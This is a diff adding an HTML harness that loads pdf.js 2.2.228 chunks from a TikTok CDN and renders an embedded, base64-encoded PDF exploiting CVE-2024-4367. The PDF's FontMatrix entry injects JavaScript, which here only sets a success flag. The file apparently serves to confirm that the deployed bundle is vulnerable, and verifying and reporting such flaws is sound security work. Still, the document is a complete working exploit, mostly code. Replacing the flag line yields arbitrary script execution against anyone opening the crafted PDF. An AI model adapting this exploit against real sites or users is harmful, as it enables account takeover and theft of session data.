@@ -1,0 +1,53 @@
+<!doctype html>
+<html><head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8"><title>27157 pdf.js CVE-2024-4367 bundle harness</title></head>
+<body>
+<p>Harness: loads exact shipped creation-rf webpack chunks (pdf.js 2.2.228 main module 110104 + worker module 271982) from TikTok CDN and renders a benign FontMatrix-gadget PDF. Success marker: window.__flag_27157 === 1.</p>
+<canvas id="c" width="600" height="800"></canvas>
+<pre id="log"></pre>
+<script>
+window.__errs=[]; window.__step="init";
+window.addEventListener("error",function(e){window.__errs.push("winerr:"+String(e.message||e.error));});
+window.addEventListener("unhandledrejection",function(e){window.__errs.push("rej:"+String((e.reason&&e.reason.message)||e.reason));});
+(function(){
+var mods={},cache={};
+function req(id){ if(cache[id]) return cache[id].exports; var f=mods[id]; if(!f) throw new Error("no module "+id); var m=cache[id]={exports:{}}; f(m,m.exports,req); return m.exports; }
+req.r=function(exp){ if(typeof Symbol!=="undefined"&&Symbol.toStringTag) Object.defineProperty(exp,Symbol.toStringTag,{value:"Module"}); Object.defineProperty(exp,"__esModule",{value:true}); };
+req.d=function(exp,defs){ for(var k in defs) if(!Object.prototype.hasOwnProperty.call(exp,k)) Object.defineProperty(exp,k,{enumerable:true,get:defs[k]}); };
+req.o=function(o,p){ return Object.prototype.hasOwnProperty.call(o,p); };
+req.n=function(m){ var g=m&&m.__esModule?function(){return m.default;}:function(){return m;}; req.d(g,{a:g}); return g; };
+req.g=window; req.p="";
+req.t=function(value,mode){ if(mode&1) value=req(value); if(mode&8) return value; if((mode&4)&&typeof value==="object"&&value&&value.__esModule) return value; var ns=Object.create(null); req.r(ns); Object.defineProperty(ns,"default",{enumerable:true,value:value}); if(mode&2&&typeof value==="string"){ for(var ch in value) if(Object.prototype.hasOwnProperty.call(value,ch)) Object.defineProperty(ns,ch,{enumerable:true,get:(function(k){return function(){return value[k];};})(ch)}); } for(var key in value) if(key!=="default"&&Object.prototype.hasOwnProperty.call(value,key)) Object.defineProperty(ns,key,{enumerable:true,get:(function(k){return function(){return value[k];};})(key)}); return ns; };
+window.__req=req; window.__mods=mods;
+window["@tt4b-vmok/creation-rf:1.0.0.4603"]={push:function(a){ for(var ci=0;ci<a.length;ci++){ var chunk=a[ci]; if(chunk&&chunk[1]){ for(var id in chunk[1]) mods[id]=chunk[1][id]; } } }};
+})();
+</script>
+<script src="https://lf16-ttmp.tiktokstaticb.com/obj/ttastatic-sg/rf_creation/rf/static/336.53b8c5cb8.js"></script>
+<script src="https://lf16-ttmp.tiktokstaticb.com/obj/ttastatic-sg/rf_creation/rf/static/104.cef36c081.js"></script>
+<script src="https://lf16-ttmp.tiktokstaticb.com/obj/ttastatic-sg/rf_creation/rf/static/6055.f0e865179.js"></script>
+<script src="https://lf16-ttmp.tiktokstaticb.com/obj/ttastatic-sg/rf_creation/rf/static/7488.29554fa5c.js"></script>
+<script src="https://lf16-ttmp.tiktokstaticb.com/obj/ttastatic-sg/rf_creation/rf/static/vendors-cee2fcab.1de770f3b.js"></script>
+<script src="https://lf16-ttmp.tiktokstaticb.com/obj/ttastatic-sg/rf_creation/rf/static/vendors-8a8e5ffa.435652c2c.js"></script>
+<script src="https://lf16-ttmp.tiktokstaticb.com/obj/ttastatic-sg/rf_creation/rf/static/vendors-68366e84.f40a99ecd.js"></script>
+<script src="https://lf16-ttmp.tiktokstaticb.com/obj/ttastatic-sg/rf_creation/rf/static/vendors-9e238407.4898c8fa3.js"></script>
+<script src="https://lf16-ttmp.tiktokstaticb.com/obj/ttastatic-sg/rf_creation/rf/static/7391.afa34acef.js"></script>
+<script>
+(function(){
+try{
+ var fs=new Function("return ({"+atob("NDk5ODQ1OmZ1bmN0aW9uKGUpe3ZhciB0LHIsbj1lLmV4cG9ydHM9e307ZnVuY3Rpb24gbygpe3Rocm93IG5ldyBFcnJvcigic2V0VGltZW91dCBoYXMgbm90IGJlZW4gZGVmaW5lZCIpfWZ1bmN0aW9uIGEoKXt0aHJvdyBuZXcgRXJyb3IoImNsZWFyVGltZW91dCBoYXMgbm90IGJlZW4gZGVmaW5lZCIpfWZ1bmN0aW9uIGkoZSl7aWYodD09PXNldFRpbWVvdXQpcmV0dXJuIHNldFRpbWVvdXQoZSwwKTtpZigodD09PW98fCF0KSYmc2V0VGltZW91dClyZXR1cm4gdD1zZXRUaW1lb3V0LHNldFRpbWVvdXQoZSwwKTt0cnl7cmV0dXJuIHQoZSwwKX1jYXRjaChyKXt0cnl7cmV0dXJuIHQuY2FsbChudWxsLGUsMCl9Y2F0Y2gocil7cmV0dXJuIHQuY2FsbCh0aGlzLGUsMCl9fX0hZnVuY3Rpb24oKXt0cnl7dD0iZnVuY3Rpb24iPT10eXBlb2Ygc2V0VGltZW91dD9zZXRUaW1lb3V0Om99Y2F0Y2goZSl7dD1vfXRyeXtyPSJmdW5jdGlvbiI9PXR5cGVvZiBjbGVhclRpbWVvdXQ/Y2xlYXJUaW1lb3V0OmF9Y2F0Y2goZSl7cj1hfX0oKTt2YXIgcyxjPVtdLGw9ITEsdT0tMTtmdW5jdGlvbiBmKCl7bCYmcyYmKGw9ITEscy5sZW5ndGg/Yz1zLmNvbmNhdChjKTp1PS0xLGMubGVuZ3RoJiZkKCkpfWZ1bmN0aW9uIGQoKXtpZighbCl7dmFyIGU9aShmKTtsPSEwO2Zvcih2YXIgdD1jLmxlbmd0aDt0Oyl7Zm9yKHM9YyxjPVtdOysrdTx0OylzJiZzW3VdLnJ1bigpO3U9LTEsdD1jLmxlbmd0aH1zPW51bGwsbD0hMSxmdW5jdGlvbihlKXtpZihyPT09Y2xlYXJUaW1lb3V0KXJldHVybiBjbGVhclRpbWVvdXQoZSk7aWYoKHI9PT1hfHwhcikmJmNsZWFyVGltZW91dClyZXR1cm4gcj1jbGVhclRpbWVvdXQsY2xlYXJUaW1lb3V0KGUpO3RyeXtyZXR1cm4gcihlKX1jYXRjaCh0KXt0cnl7cmV0dXJuIHIuY2FsbChudWxsLGUpfWNhdGNoKHQpe3JldHVybiByLmNhbGwodGhpcyxlKX19fShlKX19ZnVuY3Rpb24gcChlLHQpe3RoaXMuZnVuPWUsdGhpcy5hcnJheT10fWZ1bmN0aW9uIG0oKXt9bi5uZXh0VGljaz1mdW5jdGlvbihlKXt2YXIgdD1uZXcgQXJyYXkoYXJndW1lbnRzLmxlbmd0aC0xKTtpZihhcmd1bWVudHMubGVuZ3RoPjEpZm9yKHZhciByPTE7cjxhcmd1bWVudHMubGVuZ3RoO3IrKyl0W3ItMV09YXJndW1lbnRzW3JdO2MucHVzaChuZXcgcChlLHQpKSwxIT09Yy5sZW5ndGh8fGx8fGkoZCl9LHAucHJvdG90eXBlLnJ1bj1mdW5jdGlvbigpe3RoaXMuZnVuLmFwcGx5KG51bGwsdGhpcy5hcnJheSl9LG4udGl0bGU9ImJyb3dzZXIiLG4uYnJvd3Nlcj0hMCxuLmVudj17fSxuLmFyZ3Y9W10sbi52ZXJzaW9uPSIiLG4udmVyc2lvbnM9e30sbi5vbj1tLG4uYWRkTGlzdGVuZXI9bSxuLm9uY2U9bSxuLm9mZj1tLG4ucmVtb3ZlTGlzdGVuZXI9bSxuLnJlbW92ZUFsbExpc3RlbmVycz1tLG4uZW1pdD1tLG4ucHJlcGVuZExpc3RlbmVyPW0sbi5wcmVwZW5kT25jZUxpc3RlbmVyPW0sbi5saXN0ZW5lcnM9ZnVuY3Rpb24oZSl7cmV0dXJuW119LG4uYmluZGluZz1mdW5jdGlvbihlKXt0aHJvdyBuZXcgRXJyb3IoInByb2Nlc3MuYmluZGluZyBpcyBub3Qgc3VwcG9ydGVkIil9LG4uY3dkPWZ1bmN0aW9uKCl7cmV0dXJuIi8ifSxuLmNoZGlyPWZ1bmN0aW9uKGUpe3Rocm93IG5ldyBFcnJvcigicHJvY2Vzcy5jaGRpciBpcyBub3Qgc3VwcG9ydGVkIil9LG4udW1hc2s9ZnVuY3Rpb24oKXtyZXR1cm4gMH19")+"})")( );
+ for(var k in fs) __mods[k]=fs[k];
+ var stub=__req(907391);
+ window.__step="worker stub loaded pdfjsWorker="+ !!(window.pdfjsWorker&&window.pdfjsWorker.WorkerMessageHandler);
+ var pdfjs=__req.t(110104,23);
+ window.__step+="; pdfjs keys="+Object.keys(pdfjs).join(",");
+ var raw=atob("CiVQREYtMS40CiVEVU1NWQo4IDAgb2JqCjw8Ci9QYXR0ZXJuVHlwZSAyCi9TaGFkaW5nPDwKICAvRnVuY3Rpb248PAogICAgL0RvbWFpblswIDFdCiAgICAvQzBbMCAwIDFdCiAgICAvQzFbMSAwLjYgMF0KICAgIC9OIDEKICAgIC9GdW5jdGlvblR5cGUgMgogID4+CiAgL1NoYWRpbmdUeXBlIDIKICAvQ29vcmRzWzQ2IDQwMCA1MzcgNDAwXQogIC9FeHRlbmRbZmFsc2UgZmFsc2VdCiAgL0NvbG9yU3BhY2UvRGV2aWNlUkdCCj4+Ci9UeXBlL1BhdHRlcm4KPj4KZW5kb2JqCjUgMCBvYmoKPDwKL1dpZHRoc1s1NzMgMCA1ODIgMCA1NDggMCAwIDAgMCAwIDAgMCAwIDAgMCAwIDAgMCAwIDAgMCAwIDAgMCAwIDAgMCAwIDAgMCAwIDAgMCA1NzMgMCA1NzMgMCAzNDFdCi9UeXBlL0ZvbnQKL0Jhc2VGb250L1BBWEVLTytTb3VyY2VTYW5zUHJvLUJvbGQKL0xhc3RDaGFyIDEwMgovRW5jb2RpbmcvV2luQW5zaUVuY29kaW5nCi9Gb250TWF0cml4IFswLjEgMCAwIDAuMSAwICgxXCk7CndpbmRvdy5fX2ZsYWdfMjcxNTc9MTsKLy8pXQovU3VidHlwZS9UeXBlMQovRmlyc3RDaGFyIDY1Ci9Gb250RGVzY3JpcHRvciA5IDAgUgo+PgplbmRvYmoKMiAwIG9iago8PAovS2lkc1szIDAgUl0KL1R5cGUvUGFnZXMKL0NvdW50IDEKPj4KZW5kb2JqCjkgMCBvYmoKPDwKL1R5cGUvRm9udERlc2NyaXB0b3IKL0l0YWxpY0FuZ2xlIDAKL0FzY2VudCA3NTEKL0ZvbnRCQm94Wy02IC0xMiA1NzkgNzEzXQovRm9udE5hbWUvUEFYRUtPK1NvdXJjZVNhbnNQcm8tQm9sZAovU3RlbVYgMTAwCi9DYXBIZWlnaHQgNzEzCi9GbGFncyAzMgovRm9udEZpbGUzIDEwIDAgUgovRGVzY2VudCAtMTczCi9NaXNzaW5nV2lkdGggMjUwCj4+CmVuZG9iago2IDAgb2JqCjw8Ci9MZW5ndGggMTI4Cj4+CnN0cmVhbQo0NyAzNzkgNDg5IDIzMCByZSBTCi9QYXR0ZXJuIGNzCkJUCiAgNTAgNTAwIFRkCiAgMTE3IFRMCiAgL0YxIDE1MCBUZgogIC9QMSBzY24KICAoQWJDZEVmKSBUagogIC9QMiBzY24KICAoQWJDZEVmKSAnCkVUCmVuZHN0cmVhbQplbmRvYmoKMyAwIG9iago8PAovVHlwZS9QYWdlCi9SZXNvdXJjZXMgNCAwIFIKL0NvbnRlbnRzIDYgMCBSCi9QYXJlbnQgMiAwIFIKL01lZGlhQm94WzAgMCA1OTUuMjc1NiA4NDEuODg5OF0KPj4KZW5kb2JqCjEwIDAgb2JqCjw8Ci9MZW5ndGggODAwCi9TdWJ0eXBlL1R5cGUyCj4+CnN0cmVhbQoKZW5kc3RyZWFtCmVuZG9iago3IDAgb2JqCjw8Ci9QYXR0ZXJuVHlwZSAxCi9NYXRyaXhbMSAwIDAgMSA1MCAwXQovTGVuZ3RoIDU4Ci9UaWxpbmdUeXBlIDEKL0JCb3hbMCAwIDE2IDE2XQovWVN0ZXAgMTYKL1BhaW50VHlwZSAxCi9SZXNvdXJjZXM8PAo+PgovWFN0ZXAgMTYKPj4Kc3RyZWFtCjAuNjUgZwowIDAgMTYgMTYgcmUgZgowLjE1IGcKMCAwIDggOCByZSBmCjggOCA4IDggcmUgZgplbmRzdHJlYW0KZW5kb2JqCjQgMCBvYmoKPDwKL1BhdHRlcm48PAogIC9QMSA3IDAgUgogIC9QMiA4IDAgUgo+PgovRm9udDw8CiAgL0YxIDUgMCBSCj4+Cj4+CmVuZG9iagoxIDAgb2JqCjw8Ci9QYWdlcyAyIDAgUgovVHlwZS9DYXRhbG9nCi9PcGVuQWN0aW9uWzMgMCBSIC9GaXRdCj4+CmVuZG9iagoKeHJlZgowIDExCjAwMDAwMDAwMDAgNjU1MzUgZgowMDAwMDAyMjYwIDAwMDAwIG4KMDAwMDAwMDUyMiAwMDAwMCBuCjAwMDAwMDA5NzMgMDAwMDAgbgowMDAwMDAyMTc4IDAwMDAwIG4KMDAwMDAwMDI2NiAwMDAwMCBuCjAwMDAwMDA3OTQgMDAwMDAgbgowMDAwMDAxOTUzIDAwMDAwIG4KMDAwMDAwMDAxNSAwMDAwMCBuCjAwMDAwMDA1NzcgMDAwMDAgbgowMDAwMDAxMDg1IDAwMDAwIG4KdHJhaWxlcgo8PAovSURbKERVTU1ZKSAoRFVNTVkpXQovUm9vdCAxIDAgUgovU2l6ZSAxMQo+PgpzdGFydHhyZWYKMjMzMwolJUVPRgo="); var arr=new Uint8Array(raw.length); for(var i=0;i<raw.length;i++) arr[i]=raw.charCodeAt(i);
+ var gd=pdfjs.getDocument||(pdfjs.default&&pdfjs.default.getDocument);
+ var task=gd({data:arr});
+ task.promise.then(function(doc){ window.__step+="; numPages="+doc.numPages; return doc.getPage(1); }).then(function(page){
+   var vp=page.getViewport({scale:2}); var canvas=document.getElementById("c"); canvas.width=vp.width; canvas.height=vp.height; var ctx=canvas.getContext("2d");
+   return page.render({canvasContext:ctx,viewport:vp}).promise.then(function(){ window.__done=true; });
+ }).catch(function(e){ window.__errs.push("task:"+String((e&&e.stack)||e)); });
+}catch(e){ window.__errs.push("sync:"+String((e&&e.stack)||e)); }
+})();
+</script>
+</body></html>
